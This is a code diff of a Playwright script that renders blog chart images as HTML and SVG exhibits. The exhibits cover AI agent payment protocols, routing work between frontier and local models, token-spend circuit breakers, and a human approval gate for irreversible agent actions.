-          </div>
-        </div>
+        <table class="swiss-table">
+          <thead>
+            <tr>
+              <th style="width:22%;">Protocol Rail</th>
+              <th style="width:18%;">Stack Layer</th>
+              <th style="width:36%;">Control Mechanism</th>
+              <th style="width:24%;">Primary Role</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td style="font-weight:800; color:#0D6E52;">Stripe ACP &amp; SPT</td>
+              <td class="mono" style="font-size:14px; font-weight:700;">Checkout API</td>
+              <td>Shared Payment Tokens lock one transaction to one seller, a dollar cap, and short TTL.</td>
+              <td>Merchant APIs &amp; MCP checkout flows</td>
+            </tr>
+            <tr>
+              <td style="font-weight:800; color:#0C0F14;">Visa TAP</td>
+              <td class="mono" style="font-size:14px; font-weight:700;">Agent Identity</td>
+              <td>Cryptographically signs agent HTTP requests so stores separate real buyers from scrapers.</td>
+              <td>Verified buyer &amp; bot attestation</td>
+            </tr>
+            <tr>
+              <td style="font-weight:800; color:#8F651D; border-bottom:none;">Mastercard AP4M</td>
+              <td class="mono" style="font-size:14px; font-weight:700; border-bottom:none;">Network Mandate</td>
+              <td style="border-bottom:none;">Binds verifiable cardholder consent and spending policies directly into settlement.</td>
+              <td style="border-bottom:none;">Audit trails &amp; chargeback disputes</td>
+            </tr>
+          </tbody>
+        </table>
       `,
     }),
   },
 
-  // 9. Reserve Bench: 7 Real Workflows Stress Test
+  // 9. Reserve Bench: 7 Real Workflows Routing Split (Proportional Stacked Bar + Table)
   {
     file: 'seven-workflows-benchmark.png',
-    height: 720,
-    html: shellHtml({
-      kicker: 'Model Routing · Real Workload Split',
-      title: 'Match the model to the job, not the <span class="hl-red">loudest benchmark</span>',
-      subtitle: 'Where frontier cloud reasoning actually earns its cost vs. where fast local models win',
+    html: swissShell({
+      exhibit: 'EXHIBIT 09',
+      category: 'MODEL ROUTING ARCHITECTURE',
+      title: 'Route 80% of production work to fast or local models',
+      subtitle: 'Reserve expensive frontier cloud reasoning strictly for ambiguous multi-step synthesis',
+      source: 'Source: Seven-Workflow Production Stress Test · Local weights run at $0/token on unified-memory workstations',
       bodyHtml: `
-        <div style="display:grid; grid-template-columns:1fr 1fr; gap:28px;">
-          <div class="card-amber" style="display:flex; flex-direction:column; gap:16px;">
-            <span class="pill pill-amber" style="align-self:flex-start;">Frontier Cloud Planners</span>
-            <div style="font-size:26px; font-weight:800;">Hard Multi-Step Architecture</div>
-            <ul style="list-style:none; display:flex; flex-direction:column; gap:12px; font-size:19px;">
-              <li><strong>✓</strong> Ambiguous coding refactors across 20+ files</li>
-              <li><strong>✓</strong> Deep contract &amp; strategy synthesis</li>
-              <li><strong>✓</strong> Complex multi-tool recovery when schemas fail</li>
-            </ul>
-            <div class="mono" style="margin-top:auto; font-size:16px; font-weight:700; color:#B45309;">Use on: 15% to 20% of highest-leverage calls</div>
+        <div style="display:flex; flex-direction:column; gap:26px;">
+          <!-- Proportional Volume Allocation Bar -->
+          <div>
+            <div class="mono" style="font-size:13px; font-weight:700; color:#555C69; margin-bottom:10px; letter-spacing:0.06em;">
+              RECOMMENDED PRODUCTION TOKEN VOLUME ALLOCATION
+            </div>
+            <div style="display:flex; height:58px; width:100%; border:1.5px solid #0C0F14;">
+              <div style="width:20%; background:#0C0F14; color:#FFFFFF; display:flex; align-items:center; justify-content:center; font-family:'JetBrains Mono',monospace; font-size:17px; font-weight:700;">
+                20% FRONTIER
+              </div>
+              <div style="width:45%; background:#0D6E52; color:#FFFFFF; display:flex; align-items:center; justify-content:center; font-family:'JetBrains Mono',monospace; font-size:17px; font-weight:700;">
+                45% FAST CLOUD WORKHORSE
+              </div>
+              <div style="width:35%; background:#F2F9F6; color:#0D6E52; border-left:2px solid #0C0F14; display:flex; align-items:center; justify-content:center; font-family:'JetBrains Mono',monospace; font-size:17px; font-weight:700;">
+                35% PRIVATE LOCAL ($0/TOK)
+              </div>
+            </div>
           </div>
 
-          <div class="card-teal" style="display:flex; flex-direction:column; gap:16px;">
-            <span class="pill pill-teal" style="align-self:flex-start;">Fast Workhorse / Local Open Weights</span>
-            <div style="font-size:26px; font-weight:800;">High-Volume Private Execution</div>
-            <ul style="list-style:none; display:flex; flex-direction:column; gap:12px; font-size:19px;">
-              <li><strong>✓</strong> Document extraction, tagging, and routing</li>
-              <li><strong>✓</strong> Meeting briefs, drafts, and structured JSON</li>
-              <li><strong>✓</strong> Sensitive client data staying 100% private</li>
-            </ul>
-            <div class="mono" style="margin-top:auto; font-size:16px; font-weight:700; color:#0F766E;">Use on: 80%+ of routine runs ($0 local / pennies cloud)</div>
-          </div>
+          <table class="swiss-table">
+            <thead>
+              <tr>
+                <th style="width:24%;">Model Tier</th>
+                <th style="width:46%;">Where It Earns Its Keep</th>
+                <th style="width:30%;">Unit Cost &amp; Privacy</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td style="font-weight:800;">Frontier Cloud</td>
+                <td>Multi-file architecture refactors, complex debugging, ambiguous strategy</td>
+                <td class="mono" style="font-size:15px;">High $/token · ZDR API</td>
+              </tr>
+              <tr>
+                <td style="font-weight:800; color:#0D6E52;">Fast Workhorse</td>
+                <td>Classification, structured JSON extraction, brief synthesis, routing</td>
+                <td class="mono" style="font-size:15px;">Pennies / 1M tokens</td>
+              </tr>
+              <tr>
+                <td style="font-weight:800; color:#0D6E52; border-bottom:none;">Local Open Weights</td>
+                <td style="border-bottom:none;">Contracts, HR, finance, and high-frequency private desk loops</td>
+                <td class="mono" style="font-size:15px; font-weight:700; color:#0D6E52; border-bottom:none;">$0/token · 100% private</td>
+              </tr>
+            </tbody>
+          </table>
         </div>
       `,
     }),
   },
 
-  // 10. Reserve Bench: Why AI Bills Spike Overnight
+  // 10. Reserve Bench: Overnight AI Spend Spike Plot
   {
     file: 'token-budget-circuit-breaker.png',
-    height: 700,
-    html: shellHtml({
-      kicker: 'AI FinOps · Preventing Runaway Token Bills',
-      title: 'Three circuit breakers cut overnight spend spikes by <span class="hl-teal">80%+</span>',
-      subtitle: 'Unbounded agent loops burn hundreds of dollars while you sleep unless budgets sit in code',
+    html: swissShell({
+      exhibit: 'EXHIBIT 10',
+      category: 'AI FINOPS & CIRCUIT BREAKERS',
+      title: 'Three code guards eliminate surprise overnight token spikes',
+      subtitle: 'Cumulative cost of a flaky webhook retrying 120 times across a 40k-token context window',
+      source: 'Model: 40k-token context × 120 retries · Hard $0.50 cap + max 3 retries + prompt caching',
       bodyHtml: `
-        <div style="display:grid; grid-template-columns:1fr 1fr; gap:28px;">
-          <div class="card-red" style="display:flex; flex-direction:column; justify-content:space-between; gap:18px;">
-            <span class="pill pill-red" style="align-self:flex-start;">Unbounded Agent Loop</span>
-            <div style="font-size:26px; font-weight:800;">No Cap · Frontier Model Default</div>
-            <p style="font-size:19px; color:#374151; line-height:1.45;">
-              One flaky webhook triggers 120 retries overnight, re-sending full 40k-token context windows every single attempt.
-            </p>
-            <div class="mono" style="background:#B91C1C; color:#FFFFFF; padding:16px 20px; border-radius:10px; font-size:22px; font-weight:800;">
-              Surprise morning bill: $180+
-            </div>
-          </div>
+        <svg width="1296" height="390" viewBox="0 0 1296 390">
+          <g stroke="#E4E7EC" stroke-width="1">
+            <line x1="88" y1="30" x2="980" y2="30" />
+            <line x1="88" y1="115" x2="980" y2="115" />
+            <line x1="88" y1="200" x2="980" y2="200" />
+          </g>
+          <line x1="88" y1="285" x2="980" y2="285" stroke="#0C0F14" stroke-width="2" />
+          <g font-family="JetBrains Mono, monospace" font-size="15" font-weight="600" fill="#555C69" text-anchor="end">
+            <text x="72" y="35">$200</text>
+            <text x="72" y="120">$130</text>
+            <text x="72" y="205">$65</text>
+            <text x="72" y="290">$0</text>
+          </g>
 
-          <div class="card-teal" style="display:flex; flex-direction:column; justify-content:space-between; gap:18px;">
-            <span class="pill pill-teal" style="align-self:flex-start;">Budget-Gated Harness</span>
-            <div style="font-size:26px; font-weight:800;">3 Hard Guards in Code</div>
-            <ul style="list-style:none; display:flex; flex-direction:column; gap:12px; font-size:19px;">
-              <li><strong>1.</strong> Hard <span class="mono" style="font-weight:700;">$0.50</span> per-run ceiling + max 3 retries</li>
-              <li><strong>2.</strong> Prompt caching on static system context</li>
-              <li><strong>3.</strong> Route routine parsing to fast cheap / local models</li>
-            </ul>
-            <div class="mono" style="background:#0F766E; color:#FFFFFF; padding:16px 20px; border-radius:10px; font-size:22px; font-weight:800;">
-              Predictable run cost: $0.01 to $0.05
-            </div>
-          </div>
-        </div>
+          <!-- Unbounded Runaway Line -->
+          <polyline points="88,283 310,224 534,162 757,100 980,44" fill="none" stroke="#C7382A" stroke-width="4.2" />
+          <circle cx="980" cy="44" r="6.5" fill="#C7382A" />
+
+          <!-- Hard-Capped Flatline (trips at retry #3) -->
+          <polyline points="88,283 128,278 980,278" fill="none" stroke="#0D6E52" stroke-width="4.5" />
+          <circle cx="128" cy="278" r="6" fill="#FFFFFF" stroke="#0D6E52" stroke-width="2.8" />
+          <circle cx="980" cy="278" r="6.5" fill="#0D6E52" />
+
+          <!-- Circuit Breaker Trip Annotation -->
+          <line x1="128" y1="126" x2="128" y2="270" stroke="#0D6E52" stroke-width="1.5" stroke-dasharray="5 5" />
+          <rect x="142" y="34" width="382" height="92" fill="#F2F9F6" stroke="#0D6E52" stroke-width="1.5" />
+          <text x="160" y="62" font-family="JetBrains Mono, monospace" font-size="13" font-weight="700" fill="#0D6E52">CIRCUIT BREAKER TRIPS AT RETRY #3</text>
+          <text x="160" y="88" font-family="Plus Jakarta Sans, sans-serif" font-size="15" font-weight="600" fill="#0C0F14">1. Hard $0.50 per-run spend cap</text>
+          <text x="160" y="112" font-family="Plus Jakarta Sans, sans-serif" font-size="15" font-weight="600" fill="#0C0F14">2. Prompt caching + cheap router model</text>
+
+          <!-- Right-Edge Direct Labels -->
+          <text x="1002" y="42" font-family="Plus Jakarta Sans, sans-serif" font-size="20" font-weight="800" fill="#C7382A">Unbounded Loop</text>
+          <text x="1002" y="66" font-family="JetBrains Mono, monospace" font-size="18" font-weight="700" fill="#0C0F14">$180+ overnight</text>
+          <text x="1002" y="88" font-family="Plus Jakarta Sans, sans-serif" font-size="14" fill="#555C69">120 retries on frontier model</text>
+
+          <text x="1002" y="256" font-family="Plus Jakarta Sans, sans-serif" font-size="20" font-weight="800" fill="#0D6E52">Budget-Gated Harness</text>
+          <text x="1002" y="280" font-family="JetBrains Mono, monospace" font-size="18" font-weight="700" fill="#0C0F14">$0.05 to $0.50 max</text>
+          <text x="1002" y="302" font-family="Plus Jakarta Sans, sans-serif" font-size="14" fill="#0D6E52">Halts &amp; alerts after 3 attempts</text>
+
+          <g font-family="JetBrains Mono, monospace" font-size="14" font-weight="600" fill="#555C69" text-anchor="middle">
+            <text x="88" y="318">0</text>
+            <text x="310" y="318">30</text>
+            <text x="534" y="318">60</text>
+            <text x="757" y="318">90</text>
+            <text x="980" y="318">120</text>
+          </g>
+          <text x="534" y="358" font-family="JetBrains Mono, monospace" font-size="13" font-weight="700" fill="#0C0F14" text-anchor="middle" letter-spacing="0.06em">
+            FAILED WEBHOOK RETRY ATTEMPTS OVERNIGHT
+          </text>
+        </svg>
       `,
     }),
   },
 
-  // 11. Published Archive: Which AI to Use Right Now
+  // 11. Archive: Which AI to Use Right Now (Swiss Decision Table)
   {
     file: 'which-ai-model-map.png',
-    height: 700,
-    html: shellHtml({
-      kicker: 'Practical Model Selection · Zero Hype',
-      title: 'Three model lanes cover <span class="hl-teal">99% of real team work</span>',
-      subtitle: 'Stop paying for five overlapping chat seats when three clear roles do the job',
+    html: swissShell({
+      exhibit: 'EXHIBIT 11',
+      category: 'PRACTICAL MODEL SELECTION',
+      title: 'Three clear model lanes replace five overlapping AI seats',
+      subtitle: 'Match workload sensitivity, latency, and reasoning depth before buying another subscription',
+      source: 'Vendor-neutral architecture guide · Updated continuously at agenticarchitect.ai/blog/which-ai-to-use-right-now',
       bodyHtml: `
-        <div style="display:grid; grid-template-columns:repeat(3, 1fr); gap:24px;">
-          <div class="card" style="display:flex; flex-direction:column; gap:14px;">
-            <span class="pill pill-ink" style="align-self:flex-start;">Lane 01</span>
-            <div style="font-size:26px; font-weight:800;">Fast Daily Workhorse</div>
-            <p style="font-size:18px; color:#374151; line-height:1.45;">Quick summaries, email drafts, structured extraction, and high-volume automation.</p>
-            <div class="mono" style="margin-top:auto; font-size:15px; font-weight:700; color:#4B5563;">Priority: Speed &amp; low cost</div>
-          </div>
-          <div class="card-amber" style="display:flex; flex-direction:column; gap:14px;">
-            <span class="pill pill-amber" style="align-self:flex-start;">Lane 02</span>
-            <div style="font-size:26px; font-weight:800;">Deep Planner &amp; Coder</div>
-            <p style="font-size:18px; color:#374151; line-height:1.45;">System architecture, complex debugging, multi-file engineering, and tricky analysis.</p>
-            <div class="mono" style="margin-top:auto; font-size:15px; font-weight:700; color:#B45309;">Priority: Accuracy &amp; tool rigor</div>
-          </div>
-          <div class="card-teal" style="display:flex; flex-direction:column; gap:14px;">
-            <span class="pill pill-teal" style="align-self:flex-start;">Lane 03</span>
-            <div style="font-size:26px; font-weight:800;">Private Open Weights</div>
-            <p style="font-size:18px; color:#374151; line-height:1.45;">Contracts, finance, HR, and regulated files running in your VPC or local workstation.</p>
-            <div class="mono" style="margin-top:auto; font-size:15px; font-weight:700; color:#0F766E;">Priority: Privacy &amp; $0/token</div>
-          </div>
-        </div>
+        <table class="swiss-table">
+          <thead>
+            <tr>
+              <th style="width:22%;">Workload Lane</th>
+              <th style="width:36%;">Best Tasks</th>
+              <th style="width:22%;">Optimizes For</th>
+              <th style="width:20%;">Data Boundary</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td style="font-weight:800;">01 / Fast Daily</td>
+              <td>Inbox triage, summaries, structured extraction, high-volume automation</td>
+              <td class="mono" style="font-size:15px;">Speed &amp; low cost</td>
+              <td class="mono" style="font-size:14px; color:#555C69;">ZDR Cloud API</td>
+            </tr>
+            <tr>
+              <td style="font-weight:800; color:#8F651D;">02 / Deep Planner</td>
+              <td>Multi-file code refactors, system architecture, hard legal/financial synthesis</td>
+              <td class="mono" style="font-size:15px;">Accuracy &amp; rigor</td>
+              <td class="mono" style="font-size:14px; color:#555C69;">Enterprise / ZDR</td>
+            </tr>
+            <tr>
+              <td style="font-weight:800; color:#0D6E52; border-bottom:none;">03 / Private Local</td>
+              <td style="border-bottom:none;">Sensitive contracts, HR, financial models, $0 high-frequency workflows</td>
+              <td class="mono" style="font-size:15px; font-weight:700; color:#0D6E52; border-bottom:none;">Privacy &amp; $0/tok</td>
+              <td class="mono" style="font-size:14px; font-weight:700; color:#0D6E52; border-bottom:none;">Own VPC / Rig</td>
+            </tr>
+          </tbody>
+        </table>
       `,
     }),
   },
 
-  // 12. Published Archive: Human-in-the-Loop Standard
+  // 12. Archive: Human-in-the-Loop Standard (Architectural Gate Diagram)
   {
     file: 'hitl-draft-gate.png',
-    height: 700,
-    html: shellHtml({
-      kicker: 'Safe Autonomy · Operational Boundary',
-      title: 'Automate <span class="hl-teal">prep and drafts</span>. Gate <span class="hl-red">external actions</span>.',
-      subtitle: 'A 10-second human approval step eliminates 95% of catastrophic AI failures',
+    html: swissShell({
+      exhibit: 'EXHIBIT 12',
+      category: 'SAFE AUTONOMY STANDARD',
+      title: 'Automate reversible prep. Gate every irreversible action.',
+      subtitle: 'One 10-second human approval boundary prevents 95% of real-world agent failures',
+      source: 'Operational standard: Draft-first automation across Gmail, CRM, Notion, and payment rails',
       bodyHtml: `
-        <div style="display:grid; grid-template-columns:1fr 1fr; gap:28px;">
-          <div class="card-teal" style="display:flex; flex-direction:column; gap:16px;">
-            <span class="pill pill-teal" style="align-self:flex-start;">Run Autonomously (Reversible)</span>
-            <div style="font-size:26px; font-weight:800;">Read, Research &amp; Stage</div>
-            <ul style="list-style:none; display:flex; flex-direction:column; gap:12px; font-size:19px;">
-              <li><strong>✓</strong> Pull calendar, CRM, and public research</li>
-              <li><strong>✓</strong> Score leads and extract PDF invoice fields</li>
-              <li><strong>✓</strong> Save formatted drafts into Gmail or Notion</li>
-            </ul>
-          </div>
-          <div class="card-red" style="display:flex; flex-direction:column; gap:16px;">
-            <span class="pill pill-red" style="align-self:flex-start;">Require Human Click (Irreversible)</span>
-            <div style="font-size:26px; font-weight:800;">Send, Pay, Publish &amp; Delete</div>
-            <ul style="list-style:none; display:flex; flex-direction:column; gap:12px; font-size:19px;">
-              <li><strong>✕</strong> Emailing external clients or subscribers</li>
-              <li><strong>✕</strong> Moving money, issuing refunds, or signing terms</li>
-              <li><strong>✕</strong> Pushing unreviewed code or deleting records</li>
-            </ul>
-          </div>
-        </div>
+        <svg width="1296" height="390" viewBox="0 0 1296 390">
+          <!-- Left Zone: Autonomous Prep -->
+          <rect x="0" y="24" width="540" height="330" fill="#F2F9F6" stroke="#0D6E52" stroke-width="2" />
+          <text x="32" y="66" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#0D6E52" letter-spacing="0.06em">
+            AUTOMATE · REVERSIBLE PREP (0 BLAST RADIUS)
+          </text>
+          <line x1="32" y1="82" x2="508" y2="82" stroke="#0D6E52" stroke-width="1.2" />
+
+          <text x="32" y="132" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="800" fill="#0C0F14">1. Research &amp; Enrichment</text>
+          <text x="32" y="158" font-family="Plus Jakarta Sans, sans-serif" font-size="16" fill="#555C69">Pull calendar context, CRM notes, and public signals</text>
+
+          <text x="32" y="218" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="800" fill="#0C0F14">2. Structured Extraction</text>
+          <text x="32" y="244" font-family="Plus Jakarta Sans, sans-serif" font-size="16" fill="#555C69">Parse invoices, contracts, and tickets into validated JSON</text>
+
+          <text x="32" y="304" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="800" fill="#0C0F14">3. Stage Ready Drafts</text>
+          <text x="32" y="330" font-family="Plus Jakarta Sans, sans-serif" font-size="16" fill="#555C69">Save drafts into Gmail, Notion, or PR queue</text>
+
+          <!-- Center Human Approval Gate -->
+          <line x1="540" y1="188" x2="604" y2="188" stroke="#0C0F14" stroke-width="2.5" />
+          <polygon points="604,188 592,182 592,194" fill="#0C0F14" />
+
+          <rect x="608" y="88" width="160" height="200" fill="#0C0F14" />
+          <text x="688" y="154" font-family="JetBrains Mono, monospace" font-size="13" font-weight="700" fill="#5EEAD4" text-anchor="middle">HUMAN GATE</text>
+          <text x="688" y="196" font-family="Plus Jakarta Sans, sans-serif" font-size="28" font-weight="800" fill="#FFFFFF" text-anchor="middle">10 sec</text>
+          <text x="688" y="226" font-family="Plus Jakarta Sans, sans-serif" font-size="15" fill="#CBD5E1" text-anchor="middle">Approve / Edit</text>
+          <text x="688" y="248" font-family="Plus Jakarta Sans, sans-serif" font-size="15" fill="#CBD5E1" text-anchor="middle">or Reject</text>
+
+          <line x1="768" y1="188" x2="832" y2="188" stroke="#C7382A" stroke-width="2.5" />
+          <polygon points="832,188 820,182 820,194" fill="#C7382A" />
+
+          <!-- Right Zone: Gated Irreversible Actions -->
+          <rect x="836" y="24" width="460" height="330" fill="#FDF2F1" stroke="#C7382A" stroke-width="2" />
+          <text x="868" y="66" font-family="JetBrains Mono, monospace" font-size="14" font-weight="700" fill="#C7382A" letter-spacing="0.06em">
+            HUMAN-GATED · IRREVERSIBLE ACTIONS
+          </text>
+          <line x1="868" y1="82" x2="1264" y2="82" stroke="#C7382A" stroke-width="1.2" />
+
+          <text x="868" y="132" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="800" fill="#0C0F14">Send External Comms</text>
+          <text x="868" y="158" font-family="Plus Jakarta Sans, sans-serif" font-size="16" fill="#555C69">Client emails, Substack drops, social posts</text>
+
+          <text x="868" y="218" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="800" fill="#0C0F14">Move Money or Sign</text>
+          <text x="868" y="244" font-family="Plus Jakarta Sans, sans-serif" font-size="16" fill="#555C69">Payments, refunds, vendor renewals</text>
+
+          <text x="868" y="304" font-family="Plus Jakarta Sans, sans-serif" font-size="22" font-weight="800" fill="#0C0F14">Mutate Live State</text>
+          <text x="868" y="330" font-family="Plus Jakarta Sans, sans-serif" font-size="16" fill="#555C69">Prod deploys, CRM deletes, permission edits</text>
+        </svg>
       `,
     }),
   },
@@ -696,16 +909,15 @@ async function main() {
   try {
     for (const chart of CHARTS) {
       const page = await browser.newPage({
-        viewport: { width: 1400, height: 780 },
+        viewport: { width: 1400, height: 820 },
         deviceScaleFactor: 2,
       })
       await page.setContent(chart.html, { waitUntil: 'networkidle' })
       await page.evaluate(() => document.fonts.ready)
       await page.waitForTimeout(200)
-      const outPath = path.join(OUT_DIR, chart.file)
-      await page.screenshot({ path: outPath })
+      await page.screenshot({ path: path.join(OUT_DIR, chart.file) })
       await page.close()
-      console.log(`[charts] rendered public/images/charts/${chart.file}`)
+      console.log(`[swiss-exhibits] rendered public/images/charts/${chart.file}`)
     }
   } finally {
     await browser.close()
@@ -713,6 +925,6 @@ async function main() {
 }
 
 main().catch(err => {
-  console.error('[charts] failed:', err)
+  console.error('[swiss-exhibits] failed:', err)
   process.exitCode = 1
 })
